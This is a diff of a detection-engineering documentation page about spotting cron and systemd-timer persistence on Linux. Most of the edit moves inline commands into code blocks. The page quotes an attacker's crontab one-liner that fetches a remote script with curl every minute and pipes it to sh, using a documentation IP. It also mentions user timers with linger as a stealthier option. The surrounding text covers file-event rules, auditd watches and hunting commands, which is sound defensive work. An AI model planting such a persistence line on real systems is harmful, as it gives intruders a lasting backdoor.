@@ -17,7 +17,13 @@ Source: https://detection.studio/docs/deeper/cron-persistence
 
 ## Persistence without root
 
-Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, `(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -`, which needs no privileges because every user may own a crontab. A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
+Once an attacker has code execution as `www-data` through a web shell, they want a way back in that survives the next deploy. The usual answer is one line, which needs no privileges because every user may own a crontab:
+
+```bash
+(crontab -l; echo '* * * * * curl -s http://203.0.113.10/u.sh | sh') | crontab -
+```
+
+A more careful operator writes a systemd user timer instead. `systemctl --user enable` plus `loginctl enable-linger` keeps it running after logout, and fewer teams look in `~/.config/systemd/user/` than in `crontab -l`.
 
 Both leave the same trace on disk, a new file in a directory the scheduler reads. That makes `file_event` from Sysmon for Linux or Elastic Defend the source to build on. One rule catches the `crontab` command, a new file in `/etc/cron.d/` and a dropped timer unit, while a process rule has to guess every command that might write those files. Sysmon for Linux reports [new files only](https://detection.studio/docs/sources/linux-macos#linux-file-creation). For lines appended to a file that already exists, put an auditd `-p wa` watch on `/etc/crontab`, `/etc/cron.d/` and the other cron directories that your configuration management rarely touches, and alert on the watch's key next to this rule.
 
@@ -133,7 +139,18 @@ Hosts without a file sensor still have one signal. When `crontab` installs a new
 
 If your fleet runs on Puppet or Ansible, a new crontab owned by root is routine. Keep this rule at medium and add a second one at high with `User` values for web and database service accounts. Baseline application jobs first, as [Nextcloud's admin manual](https://docs.nextcloud.com/server/stable/admin_manual/configuration_server/background_jobs_configuration.html) runs its background jobs from the web server user's crontab.
 
-For a one-off hunt across hosts without a file sensor, list what already exists. `systemctl list-timers --all` and `ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null` show the system side, and `find / -path '*/systemd/user/*.timer' 2>/dev/null` finds user timers, which `list-timers` only shows with `--user` when you run it as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
+For a one-off hunt across hosts without a file sensor, list what already exists:
+
+```bash
+# System timers and crontabs
+systemctl list-timers --all
+ls -la /var/spool/cron/ /var/spool/cron/crontabs/ 2>/dev/null
+
+# User timers
+find / -path '*/systemd/user/*.timer' 2>/dev/null
+```
+
+`list-timers` only shows user timers with `--user`, run as their owner. Read any entry that runs `curl`, `wget` or a file in `/tmp` or `/dev/shm` line by line.
 
 ## Hunting tips
 
